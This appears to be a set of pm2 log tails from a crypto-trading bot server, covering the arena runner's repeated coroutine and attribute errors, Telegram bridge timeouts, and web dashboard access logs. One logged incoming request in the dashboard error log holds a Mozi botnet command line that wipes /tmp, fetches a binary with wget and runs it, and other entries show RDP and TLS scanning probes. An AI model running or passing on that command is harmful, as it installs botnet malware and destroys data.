@@ -1,0 +1,289 @@
+=== ARENA RUNNER LOGS ===
+[TAILING] Tailing last 50 lines for [arena_runner] process (change the value with --lines option)
+/root/.pm2/logs/arena-runner-error.log last 50 lines:
+0|arena_ru | /root/crypto-trading-arena/arena_runner.py:418: RuntimeWarning: coroutine 'DataManager.fetch_price' was never awaited
+0|arena_ru |   "crypto_news": data_manager.fetch_crypto_news()
+0|arena_ru | RuntimeWarning: Enable tracemalloc to get the object allocation traceback
+0|arena_ru | /root/crypto-trading-arena/arena_runner.py:418: RuntimeWarning: coroutine 'DataManager.fetch_alcor_pools' was never awaited
+0|arena_ru |   "crypto_news": data_manager.fetch_crypto_news()
+0|arena_ru | RuntimeWarning: Enable tracemalloc to get the object allocation traceback
+0|arena_ru | /root/crypto-trading-arena/arena_runner.py:418: RuntimeWarning: coroutine 'DataManager.fetch_pump_tokens' was never awaited
+0|arena_ru |   "crypto_news": data_manager.fetch_crypto_news()
+0|arena_ru | RuntimeWarning: Enable tracemalloc to get the object allocation traceback
+0|arena_ru | /root/crypto-trading-arena/arena_runner.py:418: RuntimeWarning: coroutine 'DataManager.fetch_stock_ohlcv' was never awaited
+0|arena_ru |   "crypto_news": data_manager.fetch_crypto_news()
+0|arena_ru | RuntimeWarning: Enable tracemalloc to get the object allocation traceback
+0|arena_ru | /root/crypto-trading-arena/arena_runner.py:418: RuntimeWarning: coroutine 'DataManager.fetch_ohlcv' was never awaited
+0|arena_ru |   "crypto_news": data_manager.fetch_crypto_news()
+0|arena_ru | RuntimeWarning: Enable tracemalloc to get the object allocation traceback
+0|arena_ru | <sys>:0: RuntimeWarning: coroutine 'DataManager.fetch_crypto_news' was never awaited
+0|arena_ru | RuntimeWarning: Enable tracemalloc to get the object allocation traceback
+0|arena_ru | <sys>:0: RuntimeWarning: coroutine 'DataManager.fetch_screener_assets' was never awaited
+0|arena_ru | RuntimeWarning: Enable tracemalloc to get the object allocation traceback
+
+/root/.pm2/logs/arena-runner-out.log last 50 lines:
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:31:01] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:31:34] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:32:06] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:32:39] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:33:11] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:33:43] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:34:15] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:34:48] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:35:20] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:35:52] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:36:25] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:36:57] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:37:29] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:38:01] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:38:34] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:39:06] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:39:38] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:40:11] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:40:43] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - ERROR] Failed to fetch stocks from Yahoo: HTTPSConnectionPool(host='query1.finance.yahoo.com', port=443): Read timed out. (read timeout=10). Generating synthetic backup.
+0|arena_ru | [DataManager - ERROR] Failed to fetch stocks from Yahoo: HTTPSConnectionPool(host='query1.finance.yahoo.com', port=443): Read timed out. (read timeout=10). Generating synthetic backup.
+0|arena_ru | [DataManager - ERROR] Failed to fetch stocks from Yahoo: ('Connection aborted.', ConnectionResetError(104, 'Connection reset by peer')). Generating synthetic backup.
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:41:48] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - ERROR] Failed to fetch stocks from Yahoo: HTTPSConnectionPool(host='query1.finance.yahoo.com', port=443): Read timed out. (read timeout=10). Generating synthetic backup.
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:42:57] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:43:30] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+0|arena_ru | [DataManager - WARNING] Failed to query live WAXP price: 'DataManager' object has no attribute '_fetch_price_sync'. Using fallback $0.0460
+0|arena_ru | [2026-06-16 19:44:02] [CRITICAL] Error in execution loop tick: 'DataManager' object has no attribute 'fetch_screener_assets'
+
+
+=== TELEGRAM BRIDGE LOGS ===
+[TAILING] Tailing last 50 lines for [telegram_bridge] process (change the value with --lines option)
+/root/.pm2/logs/telegram-bridge-error.log last 50 lines:
+1|telegram | Traceback (most recent call last):
+1|telegram |   File "/root/crypto-trading-arena/telegram_bridge.py", line 523, in <module>
+1|telegram |     bridge.start_polling_loop()
+1|telegram |     ~~~~~~~~~~~~~~~~~~~~~~~~~^^
+1|telegram |   File "/root/crypto-trading-arena/telegram_bridge.py", line 440, in start_polling_loop
+1|telegram |     res = requests.get(url, timeout=40)
+1|telegram |   File "/root/crypto-trading-arena/venv/lib/python3.14/site-packages/requests/api.py", line 87, in get
+1|telegram |     return request("get", url, params=params, **kwargs)
+1|telegram |   File "/root/crypto-trading-arena/venv/lib/python3.14/site-packages/requests/api.py", line 71, in request
+1|telegram |     return session.request(method=method, url=url, **kwargs)
+1|telegram |            ~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+1|telegram |   File "/root/crypto-trading-arena/venv/lib/python3.14/site-packages/requests/sessions.py", line 651, in request
+1|telegram |     resp = self.send(prep, **send_kwargs)
+1|telegram |   File "/root/crypto-trading-arena/venv/lib/python3.14/site-packages/requests/sessions.py", line 784, in send
+1|telegram |     r = adapter.send(request, **kwargs)
+1|telegram |   File "/root/crypto-trading-arena/venv/lib/python3.14/site-packages/requests/adapters.py", line 696, in send
+1|telegram |     resp = conn.urlopen(
+1|telegram |         method=request.method,
+1|telegram |     ...<9 lines>...
+1|telegram |         chunked=chunked,
+1|telegram |     )
+1|telegram |   File "/root/crypto-trading-arena/venv/lib/python3.14/site-packages/urllib3/connectionpool.py", line 788, in urlopen
+1|telegram |     response = self._make_request(
+1|telegram |         conn,
+1|telegram |     ...<10 lines>...
+1|telegram |         **response_kw,
+1|telegram |     )
+1|telegram |   File "/root/crypto-trading-arena/venv/lib/python3.14/site-packages/urllib3/connectionpool.py", line 534, in _make_request
+1|telegram |     response = conn.getresponse()
+1|telegram |   File "/root/crypto-trading-arena/venv/lib/python3.14/site-packages/urllib3/connection.py", line 571, in getresponse
+1|telegram |     httplib_response = super().getresponse()
+1|telegram |   File "/usr/lib/python3.14/http/client.py", line 1450, in getresponse
+1|telegram |     response.begin()
+1|telegram |     ~~~~~~~~~~~~~~^^
+1|telegram |   File "/usr/lib/python3.14/http/client.py", line 336, in begin
+1|telegram |     version, status, reason = self._read_status()
+1|telegram |                               ~~~~~~~~~~~~~~~~~^^
+1|telegram |   File "/usr/lib/python3.14/http/client.py", line 297, in _read_status
+1|telegram |     line = str(self.fp.readline(_MAXLINE + 1), "iso-8859-1")
+1|telegram |                ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^
+1|telegram |   File "/usr/lib/python3.14/socket.py", line 725, in readinto
+1|telegram |     return self._sock.recv_into(b)
+1|telegram |            ~~~~~~~~~~~~~~~~~~~~^^^
+1|telegram |   File "/usr/lib/python3.14/ssl.py", line 1304, in recv_into
+1|telegram |     return self.read(nbytes, buffer)
+1|telegram |            ~~~~~~~~~^^^^^^^^^^^^^^^^
+1|telegram |   File "/usr/lib/python3.14/ssl.py", line 1138, in read
+1|telegram |     return self._sslobj.read(len, buffer)
+1|telegram |            ~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^
+1|telegram | KeyboardInterrupt
+
+/root/.pm2/logs/telegram-bridge-out.log last 50 lines:
+1|telegram | [TelegramBridge] Long-polling loop started...
+1|telegram | [TelegramBridge] Initialized. Allowed IDs: ['1639221376']
+1|telegram | [TelegramBridge] Autonomous Social Loop started...
+1|telegram | [TelegramBridge] Long-polling loop started...
+1|telegram | [TelegramBridge] Initialized. Allowed IDs: ['1639221376']
+1|telegram | [TelegramBridge] Autonomous Social Loop started...
+1|telegram | [TelegramBridge] Long-polling loop started...
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge] Initialized. Allowed IDs: ['1639221376']
+1|telegram | [TelegramBridge] Autonomous Social Loop started...
+1|telegram | [TelegramBridge] Long-polling loop started...
+1|telegram | [TelegramBridge] Initialized. Allowed IDs: ['1639221376']
+1|telegram | [TelegramBridge] Autonomous Social Loop started...
+1|telegram | [TelegramBridge] Long-polling loop started...
+1|telegram | [TelegramBridge] Initialized. Allowed IDs: ['1639221376']
+1|telegram | [TelegramBridge] Autonomous Social Loop started...
+1|telegram | [TelegramBridge] Long-polling loop started...
+1|telegram | [TelegramBridge] Initialized. Allowed IDs: ['1639221376']
+1|telegram | [TelegramBridge] Autonomous Social Loop started...
+1|telegram | [TelegramBridge] Long-polling loop started...
+1|telegram | [TelegramBridge] Initialized. Allowed IDs: ['1639221376']
+1|telegram | [TelegramBridge] Long-polling loop started...
+1|telegram | [TelegramBridge] Autonomous Social Loop started...
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+1|telegram | [TelegramBridge - Loop Warning] Exception occurred: HTTPSConnectionPool(host='api.telegram.org', port=443): Read timed out. (read timeout=40)
+
+
+=== WEB SERVER LOGS ===
+[TAILING] Tailing last 50 lines for [web_dashboard] process (change the value with --lines option)
+/root/.pm2/logs/web-dashboard-out.log last 50 lines:
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+2|web_dash | [ArenaDashboard] Serving at http://0.0.0.0:80
+2|web_dash | [ArenaDashboard] Chat API ready at http://0.0.0.0:80/chat
+2|web_dash | [ArenaDashboard] Login required. Username: admin
+
+/root/.pm2/logs/web-dashboard-error.log last 50 lines:
+2|web_dash |     super().do_GET()
+2|web_dash |     ~~~~~~~~~~~~~~^^
+2|web_dash |   File "/usr/lib/python3.14/http/server.py", line 736, in do_GET
+2|web_dash |     f = self.send_head()
+2|web_dash |   File "/usr/lib/python3.14/http/server.py", line 831, in send_head
+2|web_dash |     self.end_headers()
+2|web_dash |     ~~~~~~~~~~~~~~~~^^
+2|web_dash |   File "/usr/lib/python3.14/http/server.py", line 598, in end_headers
+2|web_dash |     self.flush_headers()
+2|web_dash |     ~~~~~~~~~~~~~~~~~~^^
+2|web_dash |   File "/usr/lib/python3.14/http/server.py", line 602, in flush_headers
+2|web_dash |     self.wfile.write(b"".join(self._headers_buffer))
+2|web_dash |     ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+2|web_dash |   File "/usr/lib/python3.14/socketserver.py", line 845, in write
+2|web_dash |     self._sock.sendall(b)
+2|web_dash |     ~~~~~~~~~~~~~~~~~~^^^
+2|web_dash | ConnectionResetError: [Errno 104] Connection reset by peer
+2|web_dash | ----------------------------------------
+2|web_dash | 103.62.49.138 - - [16/Jun/2026 17:51:47] "GET / HTTP/1.1" 302 -
+2|web_dash | 129.80.165.252 - - [16/Jun/2026 17:51:48] "GET /login.html HTTP/1.1" 200 -
+2|web_dash | 113.242.11.111 - - [16/Jun/2026 18:04:41] "GET /shell?cd+/tmp;rm+-rf+*;wget+http://192.168.1.1:8088/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws HTTP/1.1" 302 -
+2|web_dash | 93.174.93.12 - - [16/Jun/2026 18:20:01] "GET / HTTP/1.0" 302 -
+2|web_dash | 80.66.83.43 - - [16/Jun/2026 18:23:39] code 400, message Bad HTTP/0.9 request type ('\\x03\\x00\\x00/*à\\x00\\x00\\x00\\x00\\x00Cookie:')
+2|web_dash | 80.66.83.43 - - [16/Jun/2026 18:23:39] "\x03\x00\x00/*à\x00\x00\x00\x00\x00Cookie: mstshash=Administr" 400 -
+2|web_dash | 46.11.196.246 - - [16/Jun/2026 18:42:22] "GET /dashboard.html HTTP/1.1" 200 -
+2|web_dash | 46.11.196.246 - - [16/Jun/2026 18:42:24] code 404, message File not found
+2|web_dash | 46.11.196.246 - - [16/Jun/2026 18:42:24] "GET /favicon.ico HTTP/1.1" 404 -
+2|web_dash | 46.11.196.246 - - [16/Jun/2026 18:42:30] "GET /bot_detail.html?bot=Aegis-Stock HTTP/1.1" 200 -
+2|web_dash | 209.38.110.188 - - [16/Jun/2026 18:54:20] "GET / HTTP/1.1" 302 -
+2|web_dash | 209.38.110.188 - - [16/Jun/2026 18:54:20] "GET /login.html HTTP/1.1" 200 -
+2|web_dash | 209.38.110.188 - - [16/Jun/2026 18:54:20] code 404, message File not found
+2|web_dash | 209.38.110.188 - - [16/Jun/2026 18:54:20] "GET /favicon.ico HTTP/1.1" 404 -
+2|web_dash | 46.11.249.178 - - [16/Jun/2026 18:58:35] "GET /dashboard.html HTTP/1.1" 302 -
+2|web_dash | 46.11.249.178 - - [16/Jun/2026 18:58:36] code 404, message File not found
+2|web_dash | 46.11.249.178 - - [16/Jun/2026 18:58:36] "GET /favicon.ico HTTP/1.1" 404 -
+2|web_dash | 46.11.249.178 - - [16/Jun/2026 18:58:43] "POST /login HTTP/1.1" 200 -
+2|web_dash | 46.11.249.178 - - [16/Jun/2026 18:58:44] "GET /dashboard.html HTTP/1.1" 200 -
+2|web_dash | 46.11.249.178 - - [16/Jun/2026 18:58:50] "GET /dashboard.html HTTP/1.1" 304 -
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:14:40] code 400, message Bad HTTP/0.9 request type ('\\x03\\x00\\x00+&à\\x00\\x00\\x00\\x00\\x00Cookie:')
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:14:40] "\x03\x00\x00+&à\x00\x00\x00\x00\x00Cookie: mstshash=zgrab" 400 -
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:15:05] "GET / HTTP/1.1" 302 -
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:16:40] code 400, message Bad HTTP/0.9 request type ('\\x16\\x03\\x01\\x00î\\x01\\x00\\x00ê\\x03\\x03\\x18"©\\x97"`å\\x0e\\x02TYêÿ£¥ò\\x9bá\\x1bé9\\x904¤d·\\x9a²ba\\x9c~')
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:16:40] "\x16\x03\x01\x00î\x01\x00\x00ê\x03\x03\x18"©\x97"`å\x0e\x02TYêÿ£¥ò\x9bá\x1bé9\x904¤d·\x9a²ba\x9c~ ]\x19\x19]¬\x04\x01+\x9bê\x8cB\x87ªªOÊ\x99þµl¹j\x91·" 400 -
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:16:57] code 400, message Bad request version ('À\\x14À')
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:16:57] "\x16\x03\x01\x01\x00\x01\x00\x00ü\x03\x03\x1b\x9fßilr.\x1e\x90ª\x0f\x07\x89¹\x1a\x98$\x99D\x83ô\x89¸·ê]µ^b5Õè h1©2ºÑíì\x9a°Dð¾\x9c·)³ïj>[µè\x83ÎfïÇ éGÄ\x00&Ì¨Ì©À/À0À+À,À\x13À\x09À\x14À" 400 -
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:18:24] "GET / HTTP/1.1" 302 -
+2|web_dash | 3.131.220.121 - - [16/Jun/2026 19:18:24] "GET /login.html HTTP/1.1" 200 -
+2|web_dash | 185.242.226.102 - - [16/Jun/2026 19:20:37] "GET / HTTP/1.1" 302 -
+2|web_dash | 185.242.226.102 - - [16/Jun/2026 19:20:37] "GET /login.html HTTP/1.1" 200 -
+2|web_dash | 46.11.196.246 - - [16/Jun/2026 19:43:06] "GET / HTTP/1.1" 200 -
+
